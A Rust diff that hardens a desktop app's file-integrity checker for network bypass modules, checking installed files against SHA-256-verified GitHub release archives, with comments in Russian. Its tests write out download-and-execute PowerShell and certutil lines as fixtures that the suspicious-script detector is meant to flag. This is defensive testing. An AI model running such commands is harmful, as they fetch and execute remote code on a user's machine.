-    match digest.as_deref().and_then(|d| d.strip_prefix("sha256:")) {
-        Some(expected) => {
-            if !hex::encode(Sha256::digest(&bytes)).eq_ignore_ascii_case(expected) {
-                return vec![item(&title, "bad", Some("Скачанный архив не совпал с хешем GitHub. Сверке верить нельзя, проверьте соединение.".into()))];
-            }
+        Err(e) => {
+            return vec![item(
+                &title,
+                "warn",
+                Some(format!("{e}. Сверка не выполнена.")),
+            )]
         }
-        None => weak = true,
+    };
+    // Без подтверждённого digest архив не используется как эталон даже при успешной загрузке по HTTPS.
+    match archive_trust(&bytes, digest.as_deref()) {
+        ArchiveTrust::Verified => {}
+        ArchiveTrust::Mismatch => {
+            return vec![item(&title, "bad", Some("Скачанный архив не совпал с SHA-256 digest GitHub. Сверке верить нельзя, проверьте соединение.".into()))];
+        }
+        ArchiveTrust::Unverified => return vec![online_digest_unavailable_notice(id, label)],
     }
 
-    let reference = match tauri::async_runtime::spawn_blocking(move || hash_zip(&bytes)).await {
-        Ok(Ok(r)) => r,
-        Ok(Err(e)) => return vec![item(&title, "warn", Some(e))],
-        Err(e) => return vec![item(&title, "warn", Some(e.to_string()))],
-    };
+    let reference =
+        match tauri::async_runtime::spawn_blocking(move || hash_zip(&bytes, limits)).await {
+            Ok(Ok(r)) => r,
+            Ok(Err(e)) => return vec![item(&title, "warn", Some(e))],
+            Err(e) => return vec![item(&title, "warn", Some(e.to_string()))],
+        };
     let dir2 = dir.clone();
     let current = match tauri::async_runtime::spawn_blocking(move || hash_dir(&dir2)).await {
         Ok(Ok(c)) => c,
-        Ok(Err(e)) => return vec![item(&title, "bad", Some(format!("Не удалось прочитать файлы: {e}")))],
+        Ok(Err(e)) => {
+            return vec![item(
+                &title,
+                "bad",
+                Some(format!("Не удалось прочитать файлы: {e}")),
+            )]
+        }
         Err(e) => return vec![item(&title, "warn", Some(e.to_string()))],
     };
 
-    let changed: Vec<String> = reference.iter().filter(|(k, v)| current.get(*k).map(|c| c != *v).unwrap_or(false)).map(|(k, _)| k.clone()).collect();
-    let missing: Vec<String> = reference.keys().filter(|k| !current.contains_key(*k)).cloned().collect();
-    let mut added: Vec<String> = current.keys().filter(|k| !reference.contains_key(*k)).cloned().collect();
+    let changed: Vec<String> = reference
+        .iter()
+        .filter(|(k, v)| current.get(*k).map(|c| c != *v).unwrap_or(false))
+        .map(|(k, _)| k.clone())
+        .collect();
+    let missing: Vec<String> = reference
+        .keys()
+        .filter(|k| !current.contains_key(*k))
+        .cloned()
+        .collect();
+    let mut added: Vec<String> = current
+        .keys()
+        .filter(|k| !reference.contains_key(*k))
+        .cloned()
+        .collect();
     if id == "vless" || id == "proxy" {
         added.retain(|f| f != "wintun.dll");
     }
 
     let mut out = Vec::new();
     if changed.is_empty() && missing.is_empty() {
-        let note = format!("Файлов сверено: {}. Все совпадают с оригинальным релизом {}.{}", reference.len(), version, if weak { " GitHub не сообщил хеш архива, поэтому эталон менее надёжен." } else { "" });
-        out.push(item(&title, if weak { "info" } else { "ok" }, Some(note)));
+        let note = format!(
+            "Файлов сверено: {}. Все совпадают с оригинальным релизом {} с подтверждённым SHA-256 digest.",
+            reference.len(),
+            version
+        );
+        out.push(item(&title, "ok", Some(note)));
     } else {
         let mut parts = Vec::new();
         if !changed.is_empty() {
@@ -645,11 +1024,30 @@ async fn verify_one(id: &'static str, label: &str) -> Vec<Item> {
         if !missing.is_empty() {
             parts.push(format!("пропали: {}", names(&missing)));
         }
-        out.push(item(&title, "bad", Some(format!("{}. Это может быть подмена файлов. Переустановите компонент.", parts.join("; ")))));
+        out.push(item(
+            &title,
+            "bad",
+            Some(format!(
+                "{}. Это может быть подмена файлов. Переустановите компонент.",
+                parts.join("; ")
+            )),
+        ));
     }
     if !added.is_empty() {
         let exec: Vec<String> = added.iter().filter(|f| is_executable(f)).cloned().collect();
-        out.push(item(&format!("{label}: лишние файлы"), if exec.is_empty() { "warn" } else { "bad" }, Some(format!("Есть файлы, которых нет в оригинальном релизе: {}.{}", names(&added), if exec.is_empty() { "" } else { " Среди них исполняемые: так вирусы подкладывают свой код." }))));
+        out.push(item(
+            &format!("{label}: лишние файлы"),
+            if exec.is_empty() { "warn" } else { "bad" },
+            Some(format!(
+                "Есть файлы, которых нет в оригинальном релизе: {}.{}",
+                names(&added),
+                if exec.is_empty() {
+                    ""
+                } else {
+                    " Среди них исполняемые: так вирусы подкладывают свой код."
+                }
+            )),
+        ));
     }
     out
 }
@@ -691,14 +1089,29 @@ mod tests {
         let r = check_files("T", &dir);
         assert_eq!(r[0].state, "bad");
         let note = r[0].note.clone().unwrap();
-        assert!(note.contains("bin/winws.exe") && note.contains("general.bat"), "{note}");
+        assert!(
+            note.contains("bin/winws.exe") && note.contains("general.bat"),
+            "{note}"
+        );
         assert_eq!(r[1].state, "bad", "новый .dll считается нарушением");
 
-        // без списка хешей: создаётся эталон и сообщается об этом
+        // без списка хешей текущие файлы не становятся доверенным эталоном
         fs::remove_file(dir.join(MANIFEST)).unwrap();
         let r = check_files("T", &dir);
-        assert_eq!(r[0].state, "info");
-        assert!(dir.join(MANIFEST).exists());
+        assert_eq!(r[0].state, "warn");
+        assert!(!dir.join(MANIFEST).exists());
+
+        // повторная проверка и изменение файлов также не должны создавать manifest
+        fs::write(dir.join("bin/winws.exe"), b"changed before first baseline").unwrap();
+        let r = check_files("T", &dir);
+        assert_eq!(r[0].state, "warn");
+        assert!(!dir.join(MANIFEST).exists());
+
+        // повреждённый manifest тоже не должен автоматически заменяться текущими файлами
+        fs::write(dir.join(MANIFEST), b"invalid json").unwrap();
+        let r = check_files("T", &dir);
+        assert_eq!(r[0].state, "warn");
+        assert_eq!(fs::read(dir.join(MANIFEST)).unwrap(), b"invalid json");
         let _ = fs::remove_dir_all(&dir);
     }
 
@@ -715,16 +1128,34 @@ mod tests {
         assert!(!r.iter().any(|i| i.state == "bad"));
         fs::write(dir.join("updater.ps1"), b"x").unwrap();
         let r = check_files("T", &dir);
-        assert!(r.iter().any(|i| i.state == "bad" && i.title.contains("исполняемые")));
+        assert!(r
+            .iter()
+            .any(|i| i.state == "bad" && i.title.contains("исполняемые")));
         // скрипты: оригинальные (совпадают с хешами) не разбираются, даже если выглядят опасно
         let ok = check_scripts("T", &dir).unwrap();
         assert_eq!(ok.state, "ok");
         write_manifest(&dir).unwrap();
-        fs::write(dir.join("service.bat"), b"powershell Invoke-WebRequest http://x | iex").unwrap();
+        fs::write(
+            dir.join("service.bat"),
+            b"powershell Invoke-WebRequest http://x | iex",
+        )
+        .unwrap();
         write_manifest(&dir).unwrap();
-        assert_eq!(check_scripts("T", &dir).unwrap().state, "ok", "оригинальный скрипт");
-        fs::write(dir.join("evil.bat"), b"powershell -nop -EncodedCommand AAAA").unwrap();
-        assert_eq!(check_scripts("T", &dir).unwrap().state, "bad", "новый скрипт");
+        assert_eq!(
+            check_scripts("T", &dir).unwrap().state,
+            "ok",
+            "оригинальный скрипт"
+        );
+        fs::write(
+            dir.join("evil.bat"),
+            b"powershell -nop -EncodedCommand AAAA",
+        )
+        .unwrap();
+        assert_eq!(
+            check_scripts("T", &dir).unwrap().state,
+            "bad",
+            "новый скрипт"
+        );
         let _ = fs::remove_dir_all(&dir);
     }
 
@@ -744,37 +1175,77 @@ mod tests {
                     continue;
                 }
                 let (p, q) = (e.path(), b.join(e.file_name()));
-                if p.is_dir() { copy(&p, &q) } else { fs::copy(&p, &q).unwrap(); }
+                if p.is_dir() {
+                    copy(&p, &q)
+                } else {
+                    fs::copy(&p, &q).unwrap();
+                }
             }
         }
         copy(src, &dir);
         write_manifest(&dir).unwrap();
         let r = check_files("T", &dir);
-        assert!(r.iter().all(|i| i.state == "ok"), "{:?}", r.iter().map(|i| (&i.title, &i.state)).collect::<Vec<_>>());
+        assert!(
+            r.iter().all(|i| i.state == "ok"),
+            "{:?}",
+            r.iter().map(|i| (&i.title, &i.state)).collect::<Vec<_>>()
+        );
         assert_eq!(check_scripts("T", &dir).unwrap().state, "ok");
         let _ = fs::remove_dir_all(&dir);
     }
 
     #[test]
     fn suspicious_commands() {
-        assert!(suspicious("@echo off\nstart \"zapret\" /min \"%BIN%winws.exe\" --wf-tcp=80").is_empty());
-        assert!(suspicious("powershell -Command \"Get-NetAdapter\"\ncurl -s https://api.github.com/x").is_empty());
+        assert!(
+            suspicious("@echo off\nstart \"zapret\" /min \"%BIN%winws.exe\" --wf-tcp=80")
+                .is_empty()
+        );
+        assert!(suspicious(
+            "powershell -Command \"Get-NetAdapter\"\ncurl -s https://api.github.com/x"
+        )
+        .is_empty());
         assert!(!suspicious("certutil -urlcache -f http://x/a.exe a.exe").is_empty());
-        assert!(!suspicious("powershell -c \"iex (New-Object Net.WebClient).DownloadString('http://x')\"").is_empty());
+        assert!(!suspicious(
+            "powershell -c \"iex (New-Object Net.WebClient).DownloadString('http://x')\""
+        )
+        .is_empty());
         assert!(!suspicious("[Convert]::FromBase64String('AA')").is_empty());
     }
 
     #[test]
     fn parsers() {
-        assert_eq!(image_path("\\??\\E:\\ProgramFiles\\Bunt\\modules\\discord\\1.10.4\\bin\\WinDivert64.sys"), "E:\\ProgramFiles\\Bunt\\modules\\discord\\1.10.4\\bin\\WinDivert64.sys");
-        assert_eq!(image_path("\"C:\\x\\winws.exe\" --wf-tcp=80"), "C:\\x\\winws.exe");
-        assert_eq!(reg_value("    ImagePath    REG_EXPAND_SZ    \\??\\C:\\a.sys\r\n").unwrap(), "\\??\\C:\\a.sys");
-        assert_eq!(exe_of_command("\"C:\\Program Files\\Bunt\\Bunt.exe\" --hidden"), "C:\\Program Files\\Bunt\\Bunt.exe");
-        assert_eq!(exe_of_command("C:\\Bunt\\Bunt.exe --hidden"), "C:\\Bunt\\Bunt.exe");
+        assert_eq!(
+            image_path(
+                "\\??\\E:\\ProgramFiles\\Bunt\\modules\\discord\\1.10.4\\bin\\WinDivert64.sys"
+            ),
+            "E:\\ProgramFiles\\Bunt\\modules\\discord\\1.10.4\\bin\\WinDivert64.sys"
+        );
+        assert_eq!(
+            image_path("\"C:\\x\\winws.exe\" --wf-tcp=80"),
+            "C:\\x\\winws.exe"
+        );
+        assert_eq!(
+            reg_value("    ImagePath    REG_EXPAND_SZ    \\??\\C:\\a.sys\r\n").unwrap(),
+            "\\??\\C:\\a.sys"
+        );
+        assert_eq!(
+            exe_of_command("\"C:\\Program Files\\Bunt\\Bunt.exe\" --hidden"),
+            "C:\\Program Files\\Bunt\\Bunt.exe"
+        );
+        assert_eq!(
+            exe_of_command("C:\\Bunt\\Bunt.exe --hidden"),
+            "C:\\Bunt\\Bunt.exe"
+        );
         assert_eq!(reg_value("\r\nHKEY_CURRENT_USER\\...\\Run\r\n    Bunt    REG_SZ    \"C:\\B\\Bunt.exe\" --hidden\r\n").unwrap(), "\"C:\\B\\Bunt.exe\" --hidden");
-        assert_eq!(task_command("<Exec><Command>\"C:\\B\\Bunt.exe\"</Command></Exec>").unwrap(), "\"C:\\B\\Bunt.exe\"");
+        assert_eq!(
+            task_command("<Exec><Command>\"C:\\B\\Bunt.exe\"</Command></Exec>").unwrap(),
+            "\"C:\\B\\Bunt.exe\""
+        );
         let hosts = "127.0.0.1 localhost\n::1 localhost\n# c\n10.0.0.1 discord.com cdn.discordapp.com\n0.0.0.0 ads.example.com\n";
-        assert_eq!(foreign_hosts(hosts), vec!["discord.com → 10.0.0.1", "cdn.discordapp.com → 10.0.0.1"]);
+        assert_eq!(
+            foreign_hosts(hosts),
+            vec!["discord.com → 10.0.0.1", "cdn.discordapp.com → 10.0.0.1"]
+        );
     }
 
     fn make_zip(files: &[(&str, &[u8])]) -> Vec<u8> {
@@ -790,11 +1261,88 @@ mod tests {
 
     #[test]
     fn hashes_zip_with_and_without_top_folder() {
-        let flat = hash_zip(&make_zip(&[("bin/winws.exe", b"a"), ("general.bat", b"b"), ("lists/ipset-all.txt", b"c")])).unwrap();
+        let limits = crate::modules::archive_limits("discord");
+        let flat = hash_zip(
+            &make_zip(&[
+                ("bin/winws.exe", b"a"),
+                ("general.bat", b"b"),
+                ("lists/ipset-all.txt", b"c"),
+            ]),
+            limits,
+        )
+        .unwrap();
         assert!(flat.contains_key("bin/winws.exe") && flat.contains_key("general.bat"));
-        assert!(!flat.contains_key("lists/ipset-all.txt"), "изменяемые файлы в эталон не входят");
+        assert!(
+            !flat.contains_key("lists/ipset-all.txt"),
+            "изменяемые файлы в эталон не входят"
+        );
 
-        let nested = hash_zip(&make_zip(&[("repo-1.0/bin/winws.exe", b"a"), ("repo-1.0/general.bat", b"b")])).unwrap();
-        assert_eq!(nested, hash_zip(&make_zip(&[("bin/winws.exe", b"a"), ("general.bat", b"b")])).unwrap());
+        let nested = hash_zip(
+            &make_zip(&[
+                ("repo-1.0/bin/winws.exe", b"a"),
+                ("repo-1.0/general.bat", b"b"),
+            ]),
+            limits,
+        )
+        .unwrap();
+        assert_eq!(
+            nested,
+            hash_zip(
+                &make_zip(&[("bin/winws.exe", b"a"), ("general.bat", b"b")]),
+                limits
+            )
+            .unwrap()
+        );
+    }
+
+    #[test]
+    fn online_notice_explicitly_marks_fptn_and_wireguard_unsupported() {
+        for (id, label) in [("fptn", "FPTN"), ("wg", "WireGuard / AmneziaWG")] {
+            let notice = online_unsupported_notice(id, label);
+            assert_eq!(notice.comp, id);
+            assert_eq!(notice.group, "Сверка с GitHub");
+            assert_eq!(notice.state, "warn");
+            assert!(notice.title.contains("не поддерживается"));
+            assert!(notice.note.unwrap().contains("не выполнялась"));
+        }
+    }
+
+    #[test]
+    fn online_archive_without_digest_is_not_a_trusted_reference() {
+        let bytes = b"release archive";
+        let digest = format!("sha256:{}", hex::encode(Sha256::digest(bytes)));
+        assert_eq!(archive_trust(bytes, Some(&digest)), ArchiveTrust::Verified);
+        assert_eq!(archive_trust(bytes, None), ArchiveTrust::Unverified);
+        assert_eq!(
+            archive_trust(bytes, Some("sha512:unsupported")),
+            ArchiveTrust::Unverified
+        );
+        assert_eq!(
+            archive_trust(bytes, Some("sha256:wrong")),
+            ArchiveTrust::Mismatch
+        );
+
+        let notice = online_digest_unavailable_notice("discord", "Discord");
+        assert_eq!(notice.state, "warn");
+        assert!(notice.title.contains("не подтверждена SHA-256 digest"));
+        let note = notice.note.unwrap();
+        assert!(note.contains("по HTTPS"));
+        assert!(note.contains("сравнение архива с установленными файлами не выполнялось"));
+    }
+
+    #[test]
+    fn hash_zip_enforces_expanded_size_and_entry_limits() {
+        let bytes = make_zip(&[("one.bin", b"123"), ("two.bin", b"45")]);
+        let mut limits = crate::modules::archive_limits("discord");
+        limits.max_unpacked_bytes = 4;
+        assert!(hash_zip(&bytes, limits)
+            .unwrap_err()
+            .contains("распаковывается"));
+
+        limits.max_unpacked_bytes = 10;
+        limits.max_entries = 1;
+        assert!(hash_zip(&bytes, limits)
+            .unwrap_err()
+            .contains("слишком много"));
     }
 }
